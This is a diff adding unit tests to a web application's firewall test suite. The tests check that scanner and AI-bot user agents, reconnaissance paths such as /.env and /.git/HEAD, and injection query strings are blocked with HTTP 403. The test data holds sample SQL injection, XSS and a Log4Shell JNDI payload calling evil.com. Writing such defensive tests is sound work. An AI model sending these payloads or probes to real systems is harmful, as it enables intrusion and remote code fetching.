@@ -320,6 +320,43 @@ class TestSecurityAndDefenseCapabilities(unittest.TestCase):
             res = self.client.post(ep, data="test=bad", content_type="text/plain")
             self.assertEqual(res.status_code, 415, f"Endpoint {ep} did not reject text/plain")
 
+    def test_general_bots_and_scrapers_blocked(self):
+        """Verify scrapers, penetration tools, and AI bots are blocked with HTTP 403."""
+        blocked_uas = [
+            "curl/7.88.1",
+            "Wget/1.21.3",
+            "python-requests/2.28.2",
+            "sqlmap/1.7.2#stable",
+            "nikto/2.1.6",
+            "Mozilla/5.0 (compatible; GPTBot/1.0; +https://openai.com/gptbot)",
+            "ClaudeBot/1.0",
+        ]
+        for ua in blocked_uas:
+            res = self.client.get("/", headers={"User-Agent": ua})
+            self.assertEqual(res.status_code, 403, f"Bot User-Agent '{ua}' was not blocked")
+            self.assertEqual(res.json.get("shield_status"), "BOT_ACCESS_FORBIDDEN")
+
+    def test_waf_reconnaissance_probe_blocked(self):
+        """Verify WAF blocks hacker reconnaissance probes (.env, .git, etc.) with HTTP 403."""
+        probes = ["/.env", "/.git/HEAD", "/wp-admin", "/phpmyadmin", "/config.json"]
+        for p in probes:
+            res = self.client.get(p, headers={"User-Agent": "NormalBrowser/1.0"})
+            self.assertEqual(res.status_code, 403, f"Probe path '{p}' was not blocked")
+            self.assertEqual(res.json.get("shield_status"), "EXPLOIT_PAYLOAD_BLOCKED")
+
+    def test_waf_query_injection_blocked(self):
+        """Verify WAF blocks SQL injection and script injection query parameters."""
+        attacks = [
+            "/?id=1%20union%20select%201,2",
+            "/?name=%27%20or%20%271%27=%271",
+            "/?search=%3Cscript%3Ealert(1)%3C/script%3E",
+            "/?log=%24%7Bjndi:ldap://evil.com%7D",
+        ]
+        for a in attacks:
+            res = self.client.get(a, headers={"User-Agent": "NormalBrowser/1.0"})
+            self.assertEqual(res.status_code, 403, f"Attack query '{a}' was not blocked")
+            self.assertEqual(res.json.get("shield_status"), "EXPLOIT_PAYLOAD_BLOCKED")
+
 
 if __name__ == "__main__":
     unittest.main()
